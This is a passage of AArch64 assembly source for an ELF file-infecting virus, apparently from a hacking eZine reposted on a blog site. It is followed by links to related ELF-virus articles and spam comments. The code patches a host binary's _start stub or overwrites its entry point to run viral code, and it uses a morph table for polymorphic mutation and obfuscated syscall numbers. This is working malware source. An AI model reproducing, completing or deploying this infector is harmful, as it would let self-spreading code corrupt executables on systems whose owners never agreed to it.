+    ldr x3, [sp] 
+    mov x3, x3, LSR 28 
+    add x3, x3, 1 
+    mov x3, x3, LSL 28 
+    ldr x4, [sp, 512] 
+    ldr x10, [sp, 520] 
+    add x10, x10, x6 
+    mov x6, x10, LSR 12 
+    mov x4, x4, LSR 12 
+    sub x4, x4, x6 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 11 
+    sub x8, x8, 1 
+    cmp x8, x4 
+    // we're too far from the _start stub 
+    b.lt alternative_infect 
+    mov x5, x4, LSR 2 
+    mov x5, x5, LSL 5 
+    add x3, x3, x5 
+    and x5, x4, 3 
+    mov x5, x5, LSL 29 
+    add x3, x3, x5 
+    str w3, [x1] 
+    // check and parse whether add or ldr 
+    adr x3, inst 
+    ldr w3, [x3] 
+    str w3, [x1, 4] 
+    b infect_success 
+    // fall back to direct entry point hijacking 
+    // another option is to fail if non-greedy 
+    // infection is preferred 
+alternative_infect: 
+    ldr x4, [sp, 512] 
+    str x4, [x0, e_entry] 
+    b infect_success 
+
+patch_start_loop_cont: 
+    add x1, x1, 4 
+    add x6, x6, 4 
+    cmp x7, x6 
+    b.le munmap 
+    ldr w2, [x1] 
+    mov w3, w2, LSR 26 
+    cmp w3, 37 
+inst: 
+    nop 
+    b.eq munmap 
+    b patch_start_loop 
+
+infect_success: 
+    ldr x1, [sp] 
+    mov x1, x1, LSR 31 
+    str x1, [sp, 488] 
+munmap: 
+    ldr x1, [sp, 16] 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 23 
+    sub x8, x8, 41 
+    svc 0 
+    ldr x9, [sp, 488] 
+    cbz x9, revert_trunc 
+    b close 
+
+end: 
+    ldr x0, [sp, 8]        // close directory fd 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 7 
+    svc 0 
+
+    // print a delightful message 
+    eor x0, x0, x0 
+    add x0, x0, 1 
+    adr x1, printme 
+    mov x2, 8 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 24 
+    sub x8, x8, 64 
+    svc 0 
+
+die: 
+    eor x0, x1, x1 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 24 
+    sub x8, x8, 35 
+    ldr x1, [sp] 
+    mov x1, x1, LSR 22 
+    add x1, x1, 32 
+    add sp, sp, x1 
+    ldp x2, x3, [sp], 16 
+    ldp x0, x1, [sp], 16 
+    ldp x29, x30, [sp], 16 
+return_to_main: 
+    nop 
+    nop 
+    nop 
+    nop 
+    svc 0 
+
+printme: 
+    .int 0x544f4c53 
+    .int 0x0000000a 
+
+morph_tbl: 
+    .short 3 
+    .byte 0x01 
+    .byte 0x02 
+    .int 0x000000c1 
+    .int 0x000000c1 
+    .int 0x00000000 
+    .int 0x00000000 
+    .short 5 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 21 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000d01a0 
+    .int 0x001b0360 
+    .int 0x60080100 
+    .int 0x601b0360 
+    .int 0x00110220 
+    .int 0x00140280 
+    .int 0x001c0380 
+    .int 0x00110220 
+    .int 0x60130260 
+    .int 0x601e03c0 
+    .short 29 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x00000000 
+    .int 0x001c0380 
+    .int 0x00000000 
+    .int 0x000700e0 
+    .int 0x00030060 
+    .int 0x00110220 
+    .int 0x001b0360 
+    .int 0x600c0180 
+    .int 0x60040080 
+    .int 0x001a0340 
+    .short 50 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000700e0 
+    .short 102 
+    .byte 0x02 
+    .byte 0x03 
+    .int 0x00000c08 
+    .int 0x00002401 
+    .int 0x00002809 
+    .int 0x00002809 
+    .int 0x00000c08 
+    .int 0x00002401 
+    .int 0x00002401 
+    .int 0x00002809 
+    .int 0x00000c08 
+    .short 108 
+    .byte 0x01 
+    .byte 0x02 
+    .int 0x00000c08 
+    .int 0x00000c08 
+    .int 0x00000000 
+    .int 0x00000000 
+    .short 116 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 118 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 126 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x00100200 
+    .int 0x000a0140 
+    .int 0x001e03c0 
+    .int 0x00030060 
+    .int 0x00130260 
+    .int 0x001602c0 
+    .int 0x00110220 
+    .int 0x00090120 
+    .int 0x000e01c0 
+    .int 0x00140280 
+    .short 127 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000f01e0 
+    .int 0x00190320 
+    .int 0x00110220 
+    .int 0x001602c0 
+    .int 0x00100200 
+    .int 0x001e03c0 
+    .int 0x000c0180 
+    .int 0x000c0180 
+    .int 0x00090120 
+    .int 0x001602c0 
+    .short 150 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00030060 
+    .short 157 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000b0160 
+    .int 0x001602c0 
+    .int 0x000500a0 
+    .int 0x00190320 
+    .int 0x00010020 
+    .int 0x001702e0 
+    .int 0x00010020 
+    .int 0x000d01a0 
+    .int 0x00100200 
+    .int 0x000b0160 
+    .short 162 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000500a0 
+    .int 0x00100200 
+    .int 0x00190320 
+    .int 0x001a0340 
+    .int 0x00090120 
+    .int 0x600500a0 
+    .int 0x600e01c0 
+    .int 0x00130260 
+    .int 0x000e01c0 
+    .int 0x00090120 
+    .short 168 
+    .byte 0x02 
+    .byte 0x02 
+    .int 0x00000000 
+    .int 0x00000000 
+    .int 0x00003be3 
+    .int 0x00003be3 
+    .int 0x00000000 
+    .int 0x00000000 
+    .short 175 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x00010020 
+    .int 0x00180300 
+    .int 0x000d01a0 
+    .int 0x00020040 
+    .int 0x00110220 
+    .int 0x00040080 
+    .int 0x001f03e0 
+    .int 0x000e01c0 
+    .int 0x001602c0 
+    .int 0x00040080 
+    .short 178 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00020040 
+    .short 181 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 184 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000d01a0 
+    .int 0x00190320 
+    .int 0x00010020 
+    .int 0x00040080 
+    .int 0x00000000 
+    .int 0x001b0360 
+    .int 0x00010020 
+    .int 0x001b0360 
+    .int 0x001d03a0 
+    .int 0x000d01a0 
+    .short 188 
+    .byte 0x00 
+    .byte 0x02 
+    .int 0x00001c07 
+    .int 0x00001c07 
+    .short 190 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000700e0 
+    .short 204 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000500a0 
+    .int 0x000e01c0 
+    .int 0x001502a0 
+    .int 0x00180300 
+    .int 0x000500a0 
+    .int 0x00030060 
+    .int 0x00010020 
+    .int 0x001602c0 
+    .int 0x00130260 
+    .int 0x00040080 
+    .short 220 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000e01c0 
+    .short 225 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00040080 
+    .short 228 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000600c0 
+    .short 274 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00030060 
+    .short 279 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 284 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000b0160 
+    .int 0x000700e0 
+    .int 0x001c0380 
+    .int 0x001f03e0 
+    .int 0x001702e0 
+    .int 0x00110220 
+    .int 0x00080100 
+    .int 0x001c0380 
+    .int 0x000600c0 
+    .int 0x001b0360 
+    .short 285 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x00180300 
+    .int 0x000b0160 
+    .int 0x000c0180 
+    .int 0x00180300 
+    .int 0x000e01c0 
+    .int 0x00030060 
+    .int 0x001d03a0 
+    .int 0x000a0140 
+    .int 0x000b0160 
+    .int 0x001602c0 
+    .short 300 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00040080 
+    .short 305 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00030060 
+    .short 307 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x00090120 
+    .int 0x00190320 
+    .int 0x00120240 
+    .int 0x00030060 
+    .int 0x00190320 
+    .int 0x001c0380 
+    .int 0x000e01c0 
+    .int 0x001502a0 
+    .int 0x00010020 
+    .int 0x001e03c0 
+    .short 327 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000f01e0 
+    .int 0x001c0380 
+    .int 0x00190320 
+    .int 0x001d03a0 
+    .int 0x000e01c0 
+    .int 0x00080100 
+    .int 0x000b0160 
+    .int 0x00020040 
+    .int 0x001c0380 
+    .int 0x00040080 
+    .short 331 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 352 
+    .byte 0x01 
+    .byte 0x02 
+    .int 0x00000000 
+    .int 0x00000000 
+    .int 0x00000401 
+    .int 0x00000401 
+    .short 354 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000600c0 
+    .short 367 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000700e0 
+    .short 388 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00030060 
+    .short 389 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000600c0 
+    .short 391 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 396 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000600c0 
+    .short 406 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 418 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 421 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 436 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000700e0 
+    .short 439 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 441 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 443 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 446 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x00010020 
+    .short 462 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000700e0 
+    .short 467 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000700e0 
+    .short 470 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000700e0 
+    .short 476 
+    .byte 0x02 
+    .byte 0x02 
+    .int 0x00000000 
+    .int 0x00000000 
+    .int 0x00000000 
+    .int 0x00000000 
+    .int 0x0000040e 
+    .int 0x0000040e 
+    .short 478 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000c0180 
+    .short 489 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000600c0 
+    .short 492 
+    .byte 0x00 
+    .byte 0x01 
+    .int 0x000600c0 
+    .short 514 
+    .byte 0x02 
+    .byte 0x02 
+    .int 0x00000809 
+    .int 0x00000809 
+    .int 0x00000000 
+    .int 0x00000000 
+    .int 0x00000000 
+    .int 0x00000000 
+    .short 522 
+    .byte 0x00 
+    .byte 0x02 
+    .int 0x0000408 
+    .int 0x0000408 
+    .short 527 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x00080100 
+    .int 0x001a0340 
+    .int 0x001702e0 
+    .int 0x001f03e0 
+    .int 0x00100200 
+    .int 0x00100200 
+    .int 0x00140280 
+    .int 0x001d03a0 
+    .int 0x00090120 
+    .int 0x001a0340 
+    .short 535 
+    .byte 0x09 
+    .byte 0x01 
+    .int 0x000b0160 
+    .int 0x00040080 
+    .int 0x00010020 
+    .int 0x00140280 
+    .int 0x000a0140 
+    .int 0x001a0340 
+    .int 0x000e01c0 
+    .int 0x00110220 
+    .int 0x00010020 
+    .int 0x00140280 
+    .short 551 
+    .byte 0x04 
+    .byte 0x01 
+    .int 0x1c0c0d1e 
+    .int 0x69060f04 
+    .int 0x6a060f03 
+    .int 0x6a170e1a 
+    .int 0x751b0303 
+morph_tbl_end: 
+    .int 0 
+virend: 
+
+// ELF Header 
+    .struct 0 
+e_ident: 
+    .struct e_ident + 16 
+e_type: 
+    .struct e_type + 2 
+e_machine: 
+    .struct e_machine + 2 
+e_version: 
+    .struct e_version + 4 
+e_entry: 
+    .struct e_entry + 8 
+e_phoff: 
+    .struct e_phoff + 8 
+e_shoff: 
+    .struct e_shoff + 8 
+e_flags: 
+    .struct e_flags + 4 
+e_ehsize: 
+    .struct e_ehsize + 2 
+e_phentsize: 
+    .struct e_phentsize + 2 
+e_phnum: 
+    .struct e_phnum + 2 
+e_shentsize: 
+    .struct e_shentsize + 2 
+e_shnum: 
+    .struct e_shnum + 2 
+e_shstrndx: 
+
+// PHDR 
+    .struct 0 
+p_type: 
+    .struct p_type + 4 
+p_flags: 
+    .struct p_flags + 4 
+p_offset: 
+    .struct p_offset + 8 
+p_vaddr: 
+    .struct p_vaddr + 8 
+p_paddr: 
+    .struct p_paddr + 8 
+p_filesz: 
+    .struct p_filesz + 8 
+p_memsz: 
+    .struct p_memsz + 8 
+p_align: 
+
+// dirent64 
+    .struct 0 
+d_ino: 
+    .struct d_ino + 8 
+d_off: 
+    .struct d_off + 8 
+d_reclen: 
+    .struct d_reclen + 2 
+d_type: 
+    .struct d_type + 1 
+d_name:
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+2.14 84 byte aarch64 ELF
+tmp0ut
+@eZine • 4 years ago
+Linux.Linkin.pl: Another Perl x64 ELF virus
+tmp0ut
+@eZine • 1 year ago
+House of Pain: A practical approach for an x86-64 ELF virus
+tmp0ut
+@eZine • 1 year ago
+2: Dissecando ELF
+cogumelo binario
+@eZine • 3 years ago
+Polyglottar, a structured ISO+TAR+ELF polyglot
+tmp0ut
+@eZine • 1 year ago
+5x05 Elf Series - The Beginning
+phearless
+@eZine • 2 years ago
+ARM32 ELF Sizecoding
+tmp0ut
+@eZine • 1 year ago
+A Silver Bullet To ELF Projects
+tmp0ut
+@eZine • 1 year ago
+in-memory-only fd-less ELF execution (with Perl)
+tmp0ut
+@eZine • 1 year ago
+FixedASLR: .o ELF loader in a CTF task
+tmp0ut
+@eZine • 1 year ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 12 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 12 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 13 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 18 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
